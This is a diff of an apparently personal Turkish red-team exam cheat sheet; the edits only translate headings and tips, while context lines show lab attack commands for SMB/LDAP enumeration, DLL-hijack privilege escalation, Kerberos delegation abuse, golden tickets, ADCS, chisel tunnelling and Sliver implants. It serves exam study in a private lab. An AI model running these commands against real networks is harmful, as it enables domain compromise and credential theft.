@@ -1,16 +1,16 @@
 <header>
-  <div class="header-eyebrow">// ybserin — CRTeamer Lab &amp; Exam Methodology</div>
-  <h1>CRTeamer Lab <span>Methodology</span></h1>
+  <div class="header-eyebrow">// ybserin - CRTeamer Lab ve Sınav Metodolojisi</div>
+  <h1>CRTeamer Lab <span>Metodoloji</span></h1>
   <div class="header-meta">
-    <div>Lab: <span>Advanced Lab v3 / v5</span></div>
-    <div>Format: <span>Offline — AI Yok</span></div>
+    <div>Lab: <span>Kali v4, WinServer v3, Win11 v5</span></div>
+    <div>Format: <span>Offline, AI yok</span></div>
     <div>Kategoriler: <span>12</span></div>
-    <div>Amaç: <span>5 Saatlik Sınav Provası</span></div>
+    <div>Amaç: <span>5 saatlik sınav provası</span></div>
   </div>
 </header>
 
 <nav>
-  <a href="#masterflow">🧭 Master Flow</a>
+  <a href="#masterflow">🧭 Sınav akışı</a>
   <a href="#enum">🔎 Enum</a>
   <a href="#initial">🚪 Initial/C2</a>
   <a href="#privesc">🪜 Privesc</a>
@@ -31,15 +31,15 @@
   <div class="section-header">
     <div class="section-icon">🧭</div>
     <div>
-      <span class="section-tag">00 — Field Decision Tree</span>
-      <h2>Master Flow — 5 Saatlik Saldırı Döngüsü</h2>
+      <span class="section-tag">00 - Karar ağacı</span>
+      <h2>Sınav akışı: 5 saatlik saldırı döngüsü</h2>
     </div>
   </div>
 
   <div class="card">
     <div class="card-title"><span class="badge">FLOW-0</span> Ana Operasyon Akışı</div>
     <div class="flow-grid">
-      <div class="flow-step"><b>0. Foothold</b><br>Başlangıç kullanıcısı: host + ağ + domain haritası; savunmalar (SRP, Defender, RunAsPPL) ve yazılabilir noktalar.</div>
+      <div class="flow-step"><b>0. Foothold</b><br>Başlangıç kullanıcısıyla host, ağ ve domain haritasını çıkar. SRP, Defender ve RunAsPPL durumuna bak. Yazılabilir noktaları ara.</div>
       <div class="flow-step"><b>1. Local Privesc</b><br>Servis/görev/DLL/token yüzeyleri → SYSTEM/Admin → dosya ve credential erişimi.</div>
       <div class="flow-step if"><b>2. Credential var mı?</b><br>SAM/LSASS/cache/DPAPI/ticket. Varsa doğrula, yoksa AD enum ve yetki arayışına geç.</div>
       <div class="flow-step"><b>3. AD Enum</b><br>SPN, preauth, ACL, delegation, ADCS, GPO, trust; BloodHound/PowerView/LDAP.</div>
@@ -89,7 +89,7 @@ Kanıt: evidence/YYYYMMDD_NN_aciklama.txt|png
 Sonraki adım: ...</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
+      <div class="protip-label">Not</div>
       <p>Her büyük adımda shell geçmişini değil, anlamlı kanıtı kaydet. Raporun sonunda "hangi komut hangi çıktıyı üretti" sorusu tek bakışta cevaplanabilmeli.</p>
     </div>
   </div>
@@ -100,7 +100,7 @@ Sonraki adım: ...</pre>
   <div class="section-header">
     <div class="section-icon">🔎</div>
     <div>
-      <span class="section-tag">01 — Enumeration &amp; Reconnaissance</span>
+      <span class="section-tag">01 - Enum</span>
       <h2>Host, Ağ ve Domain Keşfi</h2>
     </div>
   </div>
@@ -139,7 +139,7 @@ Get-ChildItem 'C:\Shares' -Recurse -ErrorAction SilentlyContinue</pre>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">ENUM-2</span> Ağ ve AD Enum (Kali)</div>
+    <div class="card-title"><span class="badge">ENUM-2</span> Kali'den ağ ve AD enum</div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>nxc / impacket / LDAP</div>
       <pre>nxc smb 10.0.2.4 -u test.user -p 'Password123!' -d LAB --shares --users --groups
@@ -178,7 +178,7 @@ nxc ldap 10.0.2.4 -u test.user -p 'Password123!' -d LAB --bloodhound --collectio
   <div class="section-header">
     <div class="section-icon">🚪</div>
     <div>
-      <span class="section-tag">02 — Initial Access &amp; C2 Infrastructure</span>
+      <span class="section-tag">02 - Initial access ve C2</span>
       <h2>İlk Erişim, Payload ve C2</h2>
     </div>
   </div>
@@ -228,8 +228,8 @@ sessions</pre>
       <div class="flow-step win"><b>Doğrulama</b><br>İmplant çalıştır, `implants` listesinde oturum gör</div>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Sliver v1.7.9'da eski `--https` yoktur; `generate --http` kullanılır. Derleme 3-4 dakika sürebilir; bu sırada başka enum adımına geç.</p>
+      <div class="protip-label">Not</div>
+      <p>Sliver v1.7.9'da eski `--https` yok, `generate --http` kullan. Derleme 3-4 dakika sürebilir, bu sırada başka enum adımına geç.</p>
     </div>
   </div>
 </div>
@@ -239,7 +239,7 @@ sessions</pre>
   <div class="section-header">
     <div class="section-icon">🪜</div>
     <div>
-      <span class="section-tag">03 — Windows Privilege Escalation</span>
+      <span class="section-tag">03 - Windows privesc</span>
       <h2>Windows Yetki Yükseltme Metodolojisi</h2>
     </div>
   </div>
@@ -276,7 +276,7 @@ Get-ChildItem 'C:\Windows\Temp','C:\Users\Public' -Force</pre>
       <tr><td>Yazılabilir administrator script</td><td>Service/task hijack</td><td>Yazılabilir her çalıştırılan dosyayı kontrol et</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label secondary"><span class="tool-dot"></span>DLL / payload örneği (Kali mingw)</div>
+      <div class="tool-label secondary"><span class="tool-dot"></span>Kali'de mingw ile DLL</div>
       <pre>cat &gt; helper.c &lt;&lt;'EOF'
 #include &lt;windows.h&gt;
 BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID x) {
@@ -289,8 +289,8 @@ EOF
 x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Payload'ın gerçekten hangi kullanıcıyla çalıştığını doğrula (`whoami` çıktısını dosyaya yaz). Sadece dosyanın oluşması "SYSTEM oldu" demek değildir; dosya sahibini/çıktıyı kontrol et.</p>
+      <div class="protip-label">Not</div>
+      <p>Payload'ın hangi kullanıcıyla çalıştığını `whoami` çıktısını dosyaya yazıp kontrol et. Dosyanın oluşması tek başına SYSTEM olduğunu göstermez; dosya sahibine ve çıktıya bak.</p>
     </div>
   </div>
 </div>
@@ -300,7 +300,7 @@ x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
   <div class="section-header">
     <div class="section-icon">🔑</div>
     <div>
-      <span class="section-tag">04 — Credential Access &amp; Replay</span>
+      <span class="section-tag">04 - Credential</span>
       <h2>Kimlik Bilgisi Toplama ve Kullanma</h2>
     </div>
   </div>
@@ -340,7 +340,7 @@ shutdown /r /t 0</pre>
   <div class="section-header">
     <div class="section-icon">🏰</div>
     <div>
-      <span class="section-tag">05 — Active Directory / ACL / DCSync</span>
+      <span class="section-tag">05 - AD, ACL ve DCSync</span>
       <h2>AD Enumeration, ACL Abuse ve Domain Escalation</h2>
     </div>
   </div>
@@ -387,7 +387,7 @@ impacket-ticketer -nthash KRBTGT_NTHASH -domain-sid DOMAIN_SID -domain DOMAIN Ad
   <div class="section-header">
     <div class="section-icon">🎫</div>
     <div>
-      <span class="section-tag">06 — Kerberos / Delegation / Tickets</span>
+      <span class="section-tag">06 - Kerberos ve delegation</span>
       <h2>Kerberos Saldırıları</h2>
     </div>
   </div>
@@ -425,8 +425,8 @@ impacket-rbcd -action write -delegate-from 'ATTACKER$' -delegate-to 'TARGET$' -d
 impacket-getST -spn cifs/TARGET.DOMAIN -impersonate Administrator -dc-ip DC_IP 'DOMAIN/ATTACKER$:pass'</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>getST çıktısındaki `.ccache` dosyasını `KRB5CCNAME` ile kullan (`export KRB5CCNAME=...`). Şüpheli/başarısız denemede dosyayı sil, her denemeyi not et.</p>
+      <div class="protip-label">Not</div>
+      <p>getST çıktısındaki `.ccache` dosyasını kullanmak için `export KRB5CCNAME=...` yap. Başarısız denemede dosyayı sil ve her denemeyi not et.</p>
     </div>
   </div>
 </div>
@@ -436,7 +436,7 @@ impacket-getST -spn cifs/TARGET.DOMAIN -impersonate Administrator -dc-ip DC_IP '
   <div class="section-header">
     <div class="section-icon">📜</div>
     <div>
-      <span class="section-tag">07 — Active Directory Certificate Services</span>
+      <span class="section-tag">07 - ADCS</span>
       <h2>ADCS Saldırı Metodolojisi</h2>
     </div>
   </div>
@@ -476,7 +476,7 @@ certipy-ad auth -pfx administrator.pfx -dc-ip DC_IP -domain domain</pre>
   <div class="section-header">
     <div class="section-icon">📡</div>
     <div>
-      <span class="section-tag">08 — Lateral Movement &amp; Pivot</span>
+      <span class="section-tag">08 - Lateral ve pivot</span>
       <h2>Yatay Hareket, Segment Aşma ve Tünelleme</h2>
     </div>
   </div>
@@ -499,8 +499,8 @@ nxc smb DC_IP -u USER -p 'PASS' -d DOMAIN --shares
 impacket-wmiexec DOMAIN/USER:'PASS'@TARGET_IP 'whoami'</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Bir port kapalıysa hemen "yok" deme: firewall host bazlı olabilir. Aynı servise başka bir host üzerinden (pivot) erişmeyi dene; segmentation sorularında ilk bakılacak şey budur.</p>
+      <div class="protip-label">Not</div>
+      <p>Bir port kapalıysa hemen yok deme. Firewall host bazlı olabilir, aynı servise başka bir host üzerinden pivotla erişmeyi dene. Segmentasyon sorularında ilk bakılacak şey budur.</p>
     </div>
   </div>
 
@@ -535,7 +535,7 @@ chisel.exe client KALI_IP:8081 R:9000:INTERNAL_IP:9000</pre>
   <div class="section-header">
     <div class="section-icon">⚙️</div>
     <div>
-      <span class="section-tag">09 — PowerShell / .NET / Defense</span>
+      <span class="section-tag">09 - PowerShell, .NET ve savunma</span>
       <h2>Kısıtlı Ortam, JEA, SRP, AMSI ve Tool Mod</h2>
     </div>
   </div>
@@ -579,8 +579,8 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
   <div class="section-header">
     <div class="section-icon">⏱️</div>
     <div>
-      <span class="section-tag">10 — Exam Day Playbook</span>
-      <h2>Sınav Günü: Zaman, Kanıt ve Rapor</h2>
+      <span class="section-tag">10 - Sınav günü</span>
+      <h2>Sınav günü: zaman, kanıt ve rapor</h2>
     </div>
   </div>
 
@@ -604,7 +604,7 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
 - Not: başarısız denemeler ve nedenleri</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
+      <div class="protip-label">Not</div>
       <p>Takıldığın yerde panik yapma: mevcut yetkilerini listele, elindeki her credential'ı hangi hedefte kullanabileceğini sor, enum'u tekrarla. Genelde çözüm, daha önce gördüğün ama not almadığın bir çıktının içindedir.</p>
     </div>
   </div>
@@ -615,8 +615,8 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
   <div class="section-header">
     <div class="section-icon">🗺️</div>
     <div>
-      <span class="section-tag">11 — Lab Quick Map</span>
-      <h2>Bu Lab İçin Hızlı Referans</h2>
+      <span class="section-tag">11 - Lab haritası</span>
+      <h2>Bu lab için hızlı referans</h2>
     </div>
   </div>
 
@@ -634,12 +634,12 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
       <tr><td>JEA</td><td>JEA-Helpdesk @ DC</td><td>test.user bağlanır; yetkisiz cmdlet reddedilir</td></tr>
       <tr><td>Final snapshot</td><td>Kali v3 + v4, WinServer v3, Win11 v5</td><td>VirtualBox Manager → Snapshot</td></tr>
     </table>
-    <div class="mini-note">Bu kart labın kendi hızlı referansıdır; sınavda kullanılacak genel metodoloji için yukarıdaki bölümlere ve 06/07 numaralı Markdown dosyalarına bak.</div>
+    <div class="mini-note">Bu kart bu labın kendi hızlı referansı. Sınavda kullanacağın genel metodoloji için yukarıdaki bölümlere ve 06/07 numaralı dosyalara bak.</div>
   </div>
 </div>
 
 <div style="text-align:center; padding: 40px 0; color: var(--text-dim); font-family: 'Share Tech Mono', monospace; font-size: 11px; letter-spacing: 2px; border-top:1px solid var(--border); margin-top:40px;">
-  ybserin — CRTeamer Advanced Lab &nbsp;|&nbsp; Methodology Cheat Sheet &nbsp;|&nbsp; Offline / AI Yok &nbsp;|&nbsp; v1.0
+  ybserin | CRTeamer Advanced Lab | Metodoloji Cheat Sheet | Offline, AI yok | v1.0
 </div>
 
 </main>
